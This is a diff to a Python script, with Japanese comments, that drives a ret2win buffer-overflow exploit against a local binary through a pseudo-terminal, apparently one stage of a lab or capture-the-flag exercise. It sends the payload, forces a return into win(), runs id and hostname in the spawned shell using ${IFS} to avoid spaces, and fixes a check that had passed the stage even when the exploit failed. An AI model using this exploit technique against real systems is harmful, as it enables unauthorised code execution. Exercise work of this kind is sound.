@@ -40,7 +40,7 @@ def main():
     assert not any(b in b"\t\n\x0b\x0c\r " for b in payload), "win/ret に空白バイト"
 
     m, s = pty.openpty()
-    set_tty(s)
+    set_tty_canonical(s)   # ^D を EOF として使う（raw だと read が 0 を返さない）
     p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
     os.write(m, payload)
     time.sleep(0.1)
@@ -49,31 +49,23 @@ def main():
     read_for(m, 0.2)
     os.write(m, b"\x04")          # EOF → main ret → ret → win()
     time.sleep(0.3)
-    os.write(m, f"id; hostname; echo {stage_marker(7)}\n".encode())
+    os.write(m, f"id;hostname;echo${{IFS}}{stage_marker(7)}${{IFS}}OK\n".encode())
     time.sleep(0.4)
     out = read_for(m, 0.6)
     p.kill(); os.close(m); os.close(s)
 
     body = out.decode(errors="replace")
     # "PWNED_RET2WIN" は win() （C 側）の出力なので台帳の外。段階の判定は台帳の marker で見る。
-    ok = "PWNED_RET2WIN" in body and ("uid=" in body or stage_marker(7) in body)
+    ok = "PWNED_RET2WIN" in body and ("uid=" in body or f"{stage_marker(7)} OK" in body)
     log.success("ret2win 結果:\n%s", body.strip())
     log.success("win() 到達 & シェル: %s", ok)
+    return ok
 
 
 def run() -> bool:
     """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
 
-    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
-    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
-    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
+    以前は main() が何も返さず、run() の「None は成功」で畳んでいたため、
+    win() に届いていなくても PASS していた。いまは main() が bool を返す。
     """
-    try:
-        rc = main()
-    except SystemExit as e:
-        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
-    if rc is None:            # print だけで終わる段階は成功扱い
-        return True
-    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
-        return rc
-    return rc == 0            # 0/1 を返す段階
+    return bool(main())
